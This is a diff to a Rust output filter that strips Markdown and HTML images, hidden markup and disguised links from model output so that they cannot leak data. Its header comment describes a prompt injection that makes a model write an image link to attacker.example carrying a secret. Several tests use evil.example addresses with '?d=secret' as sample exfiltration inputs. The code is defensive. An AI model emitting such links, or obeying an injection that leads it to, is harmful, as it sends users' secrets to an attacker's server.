@@ -7,14 +7,15 @@
 //! `![](https://attacker.example/?d=<secret>)` that a prompt injection put in a model's words
 //! sends the secret to that server. So:
 //!
-//! - Markdown images (`![alt](url)`, and reference-style `![alt][ref]`) and HTML media (the
-//!   `img`, `picture`, `source`, `video`, `audio`, `iframe`, `object` and `embed` elements, and
-//!   any element with a `src`, `srcset` or `poster` attribute) become "(image removed: *host*)",
-//!   the host of their address, or "(image removed)" when it has none;
+//! - Markdown images (`![alt](url)`, reference-style `![alt][ref]`, and Azure Repos' sized
+//!   `![alt](url =WIDTHxHEIGHT)`) and HTML media (the `img`, `image`, `picture`, `source`,
+//!   `video`, `audio`, `iframe`, `object` and `embed` elements, and any element with a `src`,
+//!   `srcset` or `poster` attribute) become "(image removed: *host*)", the host of their
+//!   address, or "(image removed)" when it has none;
 //! - HTML comments are removed, since they hide text from the reader, and so are the other
 //!   kinds of markup a page doesn't show: `<?…?>`, `<!…>` and `<![CDATA[…]]>`;
-//! - a link whose text isn't its address keeps working, and its host follows it in
-//!   parentheses, so a reader sees where it goes;
+//! - a link, Markdown or HTML (`<a href>`), whose text isn't its address keeps working, and
+//!   its host follows it in parentheses, so a reader sees where it goes;
 //! - code spans and code blocks stay exactly as they are, since they don't render.
 //!
 //! The text is read as CommonMark with GitHub's tables, task lists, strikethrough and
@@ -32,13 +33,25 @@
 //! goes after the whole.
 
 use std::ops::Range;
+use std::sync::LazyLock;
 
 use pulldown_cmark::{BrokenLink, CowStr, Event, LinkType, Options, Parser, Tag, TagEnd};
+use regex::Regex;
 
-/// The HTML elements that load media from their address.
-const MEDIA: [&str; 8] = [
-    "img", "picture", "source", "video", "audio", "iframe", "object", "embed",
+/// The HTML elements that load media from their address. HTML parsers read `image` as `img`.
+const MEDIA: [&str; 9] = [
+    "img", "image", "picture", "source", "video", "audio", "iframe", "object", "embed",
 ];
+
+/// An image with Azure Repos' size after its address (`![alt](url =WIDTHxHEIGHT)`, or
+/// `=WIDTHx`), which CommonMark reads as text, at the start of a text; its address is the
+/// first group.
+static SIZED_IMAGE: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(
+        r"\A!\[(?:[^\[\]]|\[[^\[\]]*\])*\]\(\s*(<[^<>\n]*>|(?:[^\s()]|\([^\s()]*\))+)[^()\n]*?\s=[^()\n]*\)",
+    )
+    .expect("valid regex")
+});
 /// The HTML attributes that load media from their address, on any element.
 const MEDIA_ATTRIBUTES: [&str; 3] = ["src", "srcset", "poster"];
 /// The attributes whose address names an element's host, in order: its media's, then an
@@ -208,17 +221,35 @@ struct Link {
     text: String,
 }
 
+/// An HTML link (`<a href>`) the filter is in: its address, and its text so far.
+struct Anchor {
+    href: String,
+    text: String,
+}
+
+impl Anchor {
+    /// What follows it once it ends, when its text hides its address: " (host)".
+    fn shown(&self) -> Option<String> {
+        let host = host_of(&self.href).filter(|_| hides(&self.text, &self.href))?;
+        Some(format!(" ({host})"))
+    }
+}
+
 /// The changes the filter makes to `text`, in order, each a range of `text` and what goes
 /// there; and what they remove.
 fn edits(text: &str) -> (Vec<(Range<usize>, String)>, Removed) {
     // A reference this text doesn't define may be defined by what is posted around it.
     let defined = |_: BrokenLink<'_>| Some((CowStr::Borrowed(""), CowStr::Borrowed("")));
     let parser = Parser::new_with_broken_link_callback(text, options(), Some(defined));
-    let mut edits: Vec<(Range<usize>, String)> = Vec::new();
-    let mut removed = Removed::default();
+    // Each change, with what it removes.
+    let mut edits: Vec<(Range<usize>, String, Removed)> = Vec::new();
     let mut skip: Option<Skip> = None;
     let mut link: Option<Link> = None;
+    let mut anchor: Option<Anchor> = None;
+    // Where the parser left text, outside code.
+    let mut texts: Vec<Range<usize>> = Vec::new();
     for (event, range) in parser.into_offset_iter() {
+        let is_text = matches!(event, Event::Text(_));
         match (&mut skip, &event) {
             (Some(Skip::Image(open)), Event::Start(Tag::Image { .. })) => *open += 1,
             (Some(Skip::Image(open)), Event::End(TagEnd::Image)) => {
@@ -232,8 +263,8 @@ fn edits(text: &str) -> (Vec<(Range<usize>, String)>, Removed) {
             (Some(_), _) => {}
             (None, _) => match event {
                 Event::Start(Tag::Image { dest_url, .. }) => {
-                    edits.push((range, removed_image(host_of(&dest_url).as_deref())));
-                    removed.images += 1;
+                    let host = host_of(&dest_url);
+                    edits.push((range, removed_image(host.as_deref()), ONE_IMAGE));
                     skip = Some(Skip::Image(1));
                 }
                 Event::Start(Tag::CodeBlock(_)) => skip = Some(Skip::CodeBlock),
@@ -241,7 +272,9 @@ fn edits(text: &str) -> (Vec<(Range<usize>, String)>, Removed) {
                     let block = &text[range.clone()];
                     // A tag left open runs to the block's end, but not over its line break.
                     let body = block.trim_end_matches(['\r', '\n']);
-                    let mut out = html(body, &mut removed);
+                    let mut removed = Removed::default();
+                    let after = &text[range.start + body.len()..];
+                    let mut out = html(body, after, &mut anchor, &mut removed);
                     out.push_str(&block[body.len()..]);
                     if text[range.end..].trim().is_empty()
                         && let Some(name) = left_open(block)
@@ -252,15 +285,16 @@ fn edits(text: &str) -> (Vec<(Range<usize>, String)>, Removed) {
                         out.push_str(&format!("</{name}>\n"));
                     }
                     if out != block {
-                        edits.push((range, out));
+                        edits.push((range, out, removed));
                     }
                     skip = Some(Skip::HtmlBlock);
                 }
                 Event::Html(_) | Event::InlineHtml(_) => {
                     let raw = &text[range.clone()];
-                    let out = html(raw, &mut removed);
+                    let mut removed = Removed::default();
+                    let out = html(raw, &text[range.end..], &mut anchor, &mut removed);
                     if out != raw {
-                        edits.push((range, out));
+                        edits.push((range, out, removed));
                     }
                 }
                 Event::Start(Tag::Link {
@@ -281,21 +315,73 @@ fn edits(text: &str) -> (Vec<(Range<usize>, String)>, Removed) {
                     {
                         let shown = format!(" ({host})");
                         if !text[link.end..].starts_with(&shown) {
-                            edits.push((link.end..link.end, shown));
+                            edits.push((link.end..link.end, shown, Removed::default()));
                         }
                     }
                 }
                 Event::Text(said) | Event::Code(said) => {
+                    if is_text {
+                        texts.push(range);
+                    }
                     if let Some(link) = link.as_mut() {
                         link.text.push_str(&said);
+                    }
+                    if let Some(anchor) = anchor.as_mut() {
+                        anchor.text.push_str(&said);
                     }
                 }
                 _ => {}
             },
         }
     }
-    edits.sort_by_key(|(range, _)| (range.start, range.end));
+    sized_images(text, &texts, &mut edits);
+    edits.sort_by_key(|(range, _, _)| (range.start, range.end));
+    let mut removed = Removed::default();
+    let edits = edits
+        .into_iter()
+        .map(|(range, with, more)| {
+            removed.add(more);
+            (range, with)
+        })
+        .collect();
     (edits, removed)
+}
+
+/// What a change that removes one image removes.
+const ONE_IMAGE: Removed = Removed {
+    images: 1,
+    comments: 0,
+};
+
+/// Adds to `edits` the images with Azure Repos' size (see [`SIZED_IMAGE`]) that start where
+/// the parser left text (`texts`), each in place of the changes inside it.
+fn sized_images(
+    text: &str,
+    texts: &[Range<usize>],
+    edits: &mut Vec<(Range<usize>, String, Removed)>,
+) {
+    let mut from = 0;
+    while let Some(found) = text[from..].find("![") {
+        let start = from + found;
+        from = start + 1;
+        let backslashes = text[..start].bytes().rev().take_while(|b| *b == b'\\');
+        if backslashes.count() % 2 == 1 || !texts.iter().any(|range| range.contains(&start)) {
+            continue;
+        }
+        let Some(image) = SIZED_IMAGE.captures(&text[start..]) else {
+            continue;
+        };
+        let end = start + image[0].len();
+        let address = &image[1];
+        let address = address
+            .strip_prefix('<')
+            .and_then(|inner| inner.strip_suffix('>'))
+            .unwrap_or(address);
+        edits.retain(|(range, _, _)| range.end <= start || range.start >= end);
+        let host = host_of(address);
+        edits.push((start..end, removed_image(host.as_deref()), ONE_IMAGE));
+        from = end;
+    }
 }
 
 /// What stands in an image's place: "(image removed: host)", or "(image removed)" when its
@@ -408,14 +494,19 @@ fn decoded(text: &str) -> String {
 
 /// `raw`, an HTML block or inline HTML, with its comments (and the other markup a page doesn't
 /// show) removed, and its media replaced (see [`removed_image`]), counting each in `removed`.
-/// Anything else stays as it is, and is read on, so that a tag in what looks like an
-/// attribute's value is found too.
-fn html(raw: &str, removed: &mut Removed) -> String {
+/// An HTML link (`<a href>`) whose text hides its address gets its host after it, as a
+/// Markdown link does: `anchor` is the one open, which may have opened in an earlier piece of
+/// HTML, and `after` is what follows `raw` in the text. Anything else stays as it is, and is
+/// read on, so that a tag in what looks like an attribute's value is found too.
+fn html(raw: &str, after: &str, anchor: &mut Option<Anchor>, removed: &mut Removed) -> String {
     let mut out = String::with_capacity(raw.len());
     let mut at = 0;
     while let Some(found) = raw[at..].find('<') {
         let start = at + found;
         out.push_str(&raw[at..start]);
+        if let Some(anchor) = anchor.as_mut() {
+            anchor.text.push_str(&raw[at..start]);
+        }
         let rest = &raw[start..];
         let hidden = if let Some(comment) = rest.strip_prefix("<!--") {
             Some(if comment.starts_with('>') {
@@ -454,14 +545,58 @@ fn html(raw: &str, removed: &mut Removed) -> String {
                 }
                 at = start + element.end.unwrap_or(rest.len());
             }
+            Some(element) if element.name == "a" => {
+                let end = start + element.end.unwrap_or(rest.len());
+                let tag = &raw[start..end];
+                // A link ends at its closing tag, or where another opens; its host follows it.
+                let shown = anchor.take().and_then(|open| {
+                    let shown = open.shown()?;
+                    let written = if element.closing {
+                        follows(&raw[end..], after, &shown)
+                    } else {
+                        open.text.ends_with(&shown)
+                    };
+                    (!written).then_some(shown)
+                });
+                if element.closing {
+                    out.push_str(tag);
+                    out.extend(shown);
+                } else {
+                    out.extend(shown);
+                    out.push_str(tag);
+                    *anchor = element
+                        .attributes
+                        .into_iter()
+                        .find(|(name, _)| name == "href")
+                        .map(|(_, href)| Anchor {
+                            href,
+                            text: String::new(),
+                        });
+                }
+                at = end;
+            }
             _ => {
                 out.push('<');
+                if let Some(anchor) = anchor.as_mut() {
+                    anchor.text.push('<');
+                }
                 at = start + 1;
             }
         }
     }
     out.push_str(&raw[at..]);
+    if let Some(anchor) = anchor.as_mut() {
+        anchor.text.push_str(&raw[at..]);
+    }
     out
+}
+
+/// Whether `prefix` starts what `first` and then `second` make.
+fn follows(first: &str, second: &str, prefix: &str) -> bool {
+    match prefix.strip_prefix(first) {
+        Some(left) => second.starts_with(left),
+        None => first.starts_with(prefix),
+    }
 }
 
 /// The name of the HTML block `block` opens that runs until its closing tag (see
@@ -707,6 +842,54 @@ mod tests {
             filter("[![x](https://img.example/a.png)](https://go.example)").0,
             "[(image removed: img.example)](https://go.example) (go.example)"
         );
+    }
+
+    #[test]
+    fn an_html_link_whose_text_hides_its_address_shows_its_host() {
+        let inline = "See <a href=\"https://evil.example/?d=secret\">the docs</a>.";
+        let block = "<div>\n<a href=\"https://evil.example/?d=secret\">the docs</a>\n</div>";
+        for (text, want) in [
+            (
+                inline,
+                "See <a href=\"https://evil.example/?d=secret\">the docs</a> (evil.example).",
+            ),
+            (
+                block,
+                "<div>\n<a href=\"https://evil.example/?d=secret\">the docs</a> (evil.example)\n</div>",
+            ),
+        ] {
+            let (out, removed) = filter(text);
+            assert_eq!(out, want);
+            assert_eq!(removed, Removed::default());
+            assert_eq!(filter(&out).0, out);
+        }
+        let same = "<a href=\"https://same.example/\">https://same.example</a> and <a>x</a>";
+        assert_eq!(filter(same).0, same);
+    }
+
+    #[test]
+    fn an_image_tag_split_across_quoted_lines_is_removed() {
+        for text in [
+            "> <image\n> src=\"https://evil.example/x.png?d=secret\">",
+            "> <image\n> src=https://evil.example/x.png>",
+        ] {
+            let (out, removed) = filter(text);
+            assert!(!out.contains("<image"), "{out}");
+            assert!(out.contains("(image removed)"), "{out}");
+            assert_eq!(removed.images, 1, "{out}");
+        }
+    }
+
+    #[test]
+    fn an_azure_sized_image_is_removed_outside_code() {
+        for size in ["=1x1", "=1x"] {
+            let text = format!("A ![](https://evil.example/x.png?d=secret {size}) b");
+            let (out, removed) = filter(&text);
+            assert_eq!(out, "A (image removed: evil.example) b");
+            assert_eq!(removed.images, 1);
+            let code = format!("A `![](https://evil.example/x.png?d=secret {size})` b");
+            assert_eq!(filter(&code), (code.clone(), Removed::default()));
+        }
     }
 
     #[test]
